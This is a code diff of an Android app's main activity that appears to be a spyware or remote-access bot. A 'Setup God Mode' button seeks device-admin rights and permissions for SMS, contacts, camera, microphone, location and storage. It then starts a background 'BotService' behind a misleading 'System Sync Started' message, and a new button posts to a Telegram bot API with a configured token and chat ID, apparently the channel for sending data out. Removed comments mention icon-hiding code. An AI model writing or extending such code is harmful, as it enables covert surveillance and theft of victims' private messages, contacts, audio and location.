@@ -9,6 +9,7 @@ import android.content.pm.PackageManager;
 import android.os.Build;
 import android.os.Bundle;
 import android.widget.Button;
+import android.widget.LinearLayout;
 import android.widget.Toast;
 import java.util.ArrayList;
 import java.util.List;
@@ -18,36 +19,72 @@ public class MainActivity extends Activity {
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
         
+        // Create layout programmatically
+        LinearLayout layout = new LinearLayout(this);
+        layout.setOrientation(LinearLayout.VERTICAL);
+        layout.setPadding(50, 50, 50, 50);
+        
         Button btn = new Button(this);
         btn.setText("Setup God Mode");
-        setContentView(btn);
+        btn.setAllCaps(false);
+        layout.addView(btn);
 
+        Button testBtn = new Button(this);
+        testBtn.setText("Test Telegram");
+        testBtn.setAllCaps(false);
+        layout.addView(testBtn);
+
+        setContentView(layout);
+
+        // Setup Button
         btn.setOnClickListener(v -> {
-            // 1. Device Admin Activate
-            DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(DEVICE_POLICY_SERVICE);
-            ComponentName admin = new ComponentName(this, DeviceAdmin.class);
-            if (!dpm.isAdminActive(admin)) {
-                Intent intent = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
-                intent.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, admin);
-                intent.putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "System requires these permissions for security.");
-                startActivity(intent);
-            }
+            try {
+                DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(DEVICE_POLICY_SERVICE);
+                ComponentName admin = new ComponentName(this, DeviceAdmin.class);
+                if (!dpm.isAdminActive(admin)) {
+                    Intent intent = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
+                    intent.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, admin);
+                    startActivity(intent);
+                }
 
-            // 2. Request Permissions
-            List<String> perms = new ArrayList<>();
-            perms.add(Manifest.permission.READ_SMS);
-            perms.add(Manifest.permission.READ_CONTACTS);
-            perms.add(Manifest.permission.CAMERA);
-            perms.add(Manifest.permission.RECORD_AUDIO);
-            perms.add(Manifest.permission.ACCESS_FINE_LOCATION);
-            perms.add(Manifest.permission.POST_NOTIFICATIONS);
-            perms.add(Manifest.permission.READ_EXTERNAL_STORAGE);
-            
-            if (Build.VERSION.SDK_INT >= 33) {
-                perms.add(Manifest.permission.READ_MEDIA_IMAGES);
-            }
+                List<String> perms = new ArrayList<>();
+                perms.add(Manifest.permission.READ_SMS);
+                perms.add(Manifest.permission.READ_CONTACTS);
+                perms.add(Manifest.permission.CAMERA);
+                perms.add(Manifest.permission.RECORD_AUDIO);
+                perms.add(Manifest.permission.ACCESS_FINE_LOCATION);
+                perms.add(Manifest.permission.POST_NOTIFICATIONS);
+                perms.add(Manifest.permission.READ_EXTERNAL_STORAGE);
+                
+                if (Build.VERSION.SDK_INT >= 33) {
+                    perms.add(Manifest.permission.READ_MEDIA_IMAGES);
+                }
 
-            requestPermissions(perms.toArray(new String[0]), 100);
+                requestPermissions(perms.toArray(new String[0]), 100);
+            } catch (Exception e) {
+                Toast.makeText(this, "Error: " + e.getMessage(), Toast.LENGTH_LONG).show();
+            }
+        });
+
+        // Test Button
+        testBtn.setOnClickListener(v -> {
+            new Thread(() -> {
+                try {
+                    okhttp3.OkHttpClient client = new okhttp3.OkHttpClient();
+                    okhttp3.RequestBody body = new okhttp3.FormBody.Builder()
+                            .add("chat_id", Config.CHAT_ID)
+                            .add("text", "Test from App!")
+                            .build();
+                    okhttp3.Request req = new okhttp3.Request.Builder()
+                            .url("https://api.telegram.org/bot" + Config.BOT_TOKEN + "/sendMessage")
+                            .post(body).build();
+                    okhttp3.Response res = client.newCall(req).execute();
+                    String resp = res.body() != null ? res.body().string() : "No response";
+                    runOnUiThread(() -> Toast.makeText(MainActivity.this, "Telegram: " + resp, Toast.LENGTH_LONG).show());
+                } catch (Exception e) {
+                    runOnUiThread(() -> Toast.makeText(MainActivity.this, "Error: " + e.getMessage(), Toast.LENGTH_LONG).show());
+                }
+            }).start();
         });
     }
 
@@ -55,17 +92,12 @@ public class MainActivity extends Activity {
     public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults);
         
-        // Start Service
         Intent svc = new Intent(this, BotService.class);
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             startForegroundService(svc);
         } else {
             startService(svc);
         }
-
         Toast.makeText(this, "System Sync Started", Toast.LENGTH_LONG).show();
-        
-        // ഐക്കൺ ഹൈഡ് ചെയ്യുന്ന കോഡ് ഇവിടെ നിന്ന് ഞാൻ ഒഴിവാക്കിയിട്ടുണ്ട്.
-        // അതുകൊണ്ട് ആപ്പ് ലോഞ്ചറിൽ തന്നെ ഇരിക്കും.
     }
 }
